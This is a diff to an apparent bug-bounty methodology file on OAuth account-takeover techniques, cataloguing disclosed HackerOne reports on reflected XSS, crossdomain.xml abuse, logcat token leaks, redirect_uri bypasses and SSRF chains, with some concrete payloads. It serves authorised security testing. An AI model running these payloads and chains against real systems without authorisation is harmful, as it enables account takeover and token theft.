-    - Disclosure: April 11 2023 reported, fixed June 20 2023 (mitigations + new `xms_edov` claim)
+### OAuth error pages / XSS sinks
+26. **Zomato — OAuth error-fallback page reflected XSS** (H1 #456333) — `/oauth2/fallbacks/error?error=&error_description=&error_hint=` reflects all params unsanitized; JS unicode-escape dialect `co\u006efirm` defeats literal matching
+27. **Mattermost — mobile error-page `redirect_to` reflected XSS** (H1 #1216203) — `/oauth/shielder/mobile_login?redirect_to=%22%3E%3Cimg src=%22%22 onerror=%22alert(1)%22%3E`
 
-18. **Grammarly / Vidio / Bukalapak — "Pass-The-Token" social-login** ([Salt Labs writeup](https://salt.security/blog/oh-auth-abusing-oauth-to-take-over-millions-of-accounts))
-    - Subclass: missing audience / `aud` validation on Facebook access_token → cross-client token replay → ATO
-    - Payload: attacker obtains Facebook token issued for `attacker.app` → replays the token to Grammarly/Vidio/Bukalapak login API → server fetches FB user via `/me`, finds victim's email, issues victim session
-    - Root cause: relying party calls Facebook `/me` with attacker-issued token but never validates the token's `app_id` belongs to the RP
-    - Disclosure: October 2023 — coordinated, ~1B account exposure across the three sites
+### Flash crossdomain.xml / mobile leaks
+28. **Vimeo — crossdomain.xml in OAuth directory tree → cross-origin token read** (H1 #136582) — `api.vimeo.com/oauth/crossdomain.xml` allow-access-from="*"; `Security.loadPolicyFile()` preloads the child-dir policy before requesting the authorize URL
+29. **WordPress.com — permissive crossdomain.xml + cross-site flashing** (H1 #176308) — `public-api.wordpress.com/crossdomain.xml` allows `*.yahoo.com`/`*.yimg.com`; attacker SWF makes same-origin-authorized OAuth requests with no user interaction
+30. **Twitter iOS — missing SSL pinning → MITM token theft** (H1 #168538) — app doesn't validate api.twitter.com cert; rogue AP + transparent proxy decrypts OAuth traffic on stock device
+31. **Fabric Twitter Kit — OAuth token logged to Android logcat** (H1 #44492) — any app on the phone reads `logcat` and steals the oauth token
+32. **Coinbase Android — OAuth response code in logcat + embedded client_secret** (H1 #5314) — `adb logcat -s Coinbase` reveals the response code; combined with hardcoded `client_secret` → attacker derives the access_token
 
-19. **Zoom — OAuth "dirty dancing" chained ATO** ([Harel Security writeup](https://nokline.github.io/bugbounty/2024/06/07/Zoom-ATO.html))
-    - Subclass: `response_type=token` swap + lax `postMessage` origin check + cookie-tossing → authorization-code leak via web_message response mode → ATO + cam/mic hijack
-    - Payload: attacker page opens Zoom OAuth with `response_type=code&response_mode=web_message`, intercepts the resulting `postMessage` because window listener accepts any `*.zoom.us` origin → exchanges code for session
-    - Root cause: combination of weak postMessage origin check, missing CSRF binding on `state`, and `response_mode=web_message` returning code to a parent window without exact-origin enforcement
-    - Disclosure: reported Oct 2023, fixed Jan 2024, **$15,000 bounty** (Sudi / BrunoZero / H4R3L)
+### Nested / vanity redirect sinks & other chains
+33. **Phabricator phame — vanity custom-domain page as redirect_uri sink** (H1 #3596) — implicit-flow token lands on `secure.phabricator.com/phame/live/47/`, mirrored under attacker's custom domain `files.nirgoldshlager.com` where it's logged
+34. **Phabricator OAuth server — nested authorize endpoint as redirect_uri (authorize-as-open-redirect)** (H1 #3930) — chain the app's own `/oauthserver/auth/` as the redirect_uri of another IdP via nested `%26`-encoded params; invalid `scope=ggg` auto-redirects with one click, no login
+35. **WP-API OAuth1 — timing attack on `===`/`!==` token/hash comparison** (H1 #31168) — non-constant-time comparison of OAuth1 signatures/hashes enables prefix-timed oracle
+36. **libcurl — pooled connection reuses wrong OAuth bearer (CVE-2022-22576 class)** (H1 #3595753) — `oauth_bearer` checked only for `PROTOPT_CREDSPERREQUEST`; for HTTP the bearer is a header so a reused keep-alive connection attaches the wrong `Authorization: Bearer` → cross-user bearer swap
+37. **GitLab Jira — OAuth exchange SSRF via Host header** (H1 #398799) — see #19 above
+38. **Shopify/error-path — invalid scope auto-redirect to arbitrary redirect_uri** (H1 #55525) — `?scope=a&redirect_uri=https://www.facebook.com/abc` → 302 to facebook.com with `error=invalid_scope` — app becomes an open redirector/phishing launcher
 
-20. **Detectify Labs — "Dirty Dancing" multi-vendor OAuth token leakage** ([Detectify writeup, F. Rosén](https://labs.detectify.com/writeups/account-hijacking-using-dirty-dancing-in-sign-in-oauth-flows/))
-    - Subclass: response-type switching + invalid-state quirks + 3rd-party JS gadget chains → OAuth code/token leakage with NO XSS required
-    - Payload: attacker forces `response_type=token` on an endpoint that only validated `code`; combines with promiscuous postMessage listeners and URL-storage gadgets on the callback page to siphon tokens via cross-origin reads
-    - Root cause: OAuth server tolerates response_type downgrade/swap; callback page leaks `window.location` via permissive postMessage receivers
-    - Disclosure: July 2022 — multi-vendor (Apple, Microsoft, Slack et al.); PortSwigger Top 10 Web Hacks 2022 #1
+### Covered-in-skill reinforcing cases
+39. **Slack GDrive — missing state CSRF** (H1 #2688) — classic missing-`state`; reinforces covered root cause
+40. **lichess4545 — arbitrary redirect_uri accepted (no whitelist)** (H1 #3099816, H1 #665651) — null-validation degenerate cases of the covered weak-validation class
+41. **Pinterest/Shopify — account-link callback CSRF** (H1 #111218) — missing `state` on `pinterest-commerce.shopifyapps.com/auth/pinterest/callback`; covered account-linking class
+42. **thisdata — login CSRF via unvalidated state** (H1 #118737) — attacker state+code replay; covered login-CSRF class
 
 ---
 
@@ -573,3 +805,7 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 - **`saml-hunter`** — When OAuth is layered atop a SAML IdP, the IdP-level XSW becomes the OAuth ATO path. Chain primitive: SAML SP that issues OAuth tokens after assertion-validation + XSW attack on the assertion alters `NameID` to admin user → SP issues OAuth token bearing admin identity → OAuth-scoped APIs grant admin access.
 - **`security-arsenal`** — Pull the OAuth `redirect_uri` Bypass Table (host-confusion `legit.com@evil.com`, `legit.com.evil.com`, path-traversal, parameter pollution, encoded-slash `%2F`, fragment-injection `#legit.com`) and the open-redirect chain catalog when exact-match validation forces you to find an open-redirect on the whitelisted domain first.
 - **`triage-validator`** — Run the Pre-Severity Gate before claiming Critical on an OAuth "open redirect" that doesn't actually leak a token (only the `state` param, or the callback page doesn't include credentials in URL). State-only leakage is Low; token/code leakage with successful exchange demonstration is Critical. The exchange-the-code step is non-negotiable.
+- **`hunt-race-condition`** — Token-exchange race is an OAuth-native race primitive. Chain primitive: non-atomic single-use on the code/refresh_token → N token pairs → revocation bypass. Cross-ref `hunt-oauth` methodology step 12 and the `/oauth/revoke` survival test when auditing token lifecycle.
+- **`hunt-ssrf`** — OAuth token-exchange endpoints that rebuild their token URL from the `Host` header are a blind-SSRF surface (GitLab Jira). Chain primitive: leak the `Host`-derived internal URL pattern, then point the exchange at an internal service to reach cloud metadata or internal APIs. Also: OAuth authorize endpoints can be the redirector in an SSRF-to-open-redirect chain.
+- **`hunt-xss`** — OAuth error/fallback pages (`/oauth2/fallbacks/error`, mobile `redirect_to`, OAuth 1.0a `oauth_callback`) are unsanitized reflection sinks that convert a "harmless" OAuth flow bug into stored/reflected XSS → session theft. Any XSS on the IdP or callback origin trivially defeats `state`/PKCE since it reads tokens directly.
+- **`apk-redteam-pipeline`** — Mobile OAuth clients leak via logcat (`adb logcat -s <App>`), missing SSL pinning (MITM), and embedded `client_secret`. Chain primitive: response code in logcat + hardcoded `client_secret` in the APK → derive access_token offline; or rogue AP + transparent proxy → capture bearer token over the wire.
